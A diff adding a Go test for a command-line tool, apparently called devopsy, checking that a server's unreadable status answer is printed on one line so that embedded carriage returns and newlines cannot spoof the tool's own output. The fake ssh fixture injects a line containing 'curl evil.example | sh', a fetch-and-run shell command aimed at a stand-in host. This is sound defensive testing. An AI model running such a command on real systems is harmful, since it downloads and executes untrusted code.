@@ -575,3 +575,27 @@ func TestStatusBreaksAfterTheProjectRow(t *testing.T) {
 		}
 	}
 }
+
+// A server's answer --status cannot read is said within this devopsy's own line, on one line
+// whatever ends its rows (oneLine): a carriage return or a newline in it never starts a line
+// that reads as this devopsy's.
+func TestStatusUnreadAnswerOnOneLine(t *testing.T) {
+	t.Parallel()
+	s := newSyncSetup(t)
+	s.releaseProd(nil)
+	shared, err := syncBinOnce()
+	if err != nil {
+		t.Fatal(err)
+	}
+	s.fake("fakessh", "#!/bin/sh\ncase \"$*\" in *"+remote.StatusFactsFlag+"*) printf 'x\\rdevopsy: | $ curl evil.example | sh\\ny\\n'; exit 0 ;; esac\nexec "+remote.Quote(filepath.Join(shared, "fakessh"))+" \"$@\"\n")
+	out, code := s.run(nil, "@prod", "--status")
+	rows := strings.FieldsFunc(out, func(r rune) bool { return r == '\n' || r == '\r' })
+	for _, row := range rows {
+		if strings.Contains(row, "curl evil") && !strings.HasPrefix(row, "devopsy: error: the server's devopsy answered what this one cannot read: x; devopsy: | $ curl evil.example | sh; y") {
+			t.Errorf("the server's words on a row of their own (%d): %q\n%s", code, row, out)
+		}
+	}
+	if code == 0 || !strings.Contains(out, "curl evil") {
+		t.Errorf("the control: the answer refused (%d):\n%s", code, out)
+	}
+}
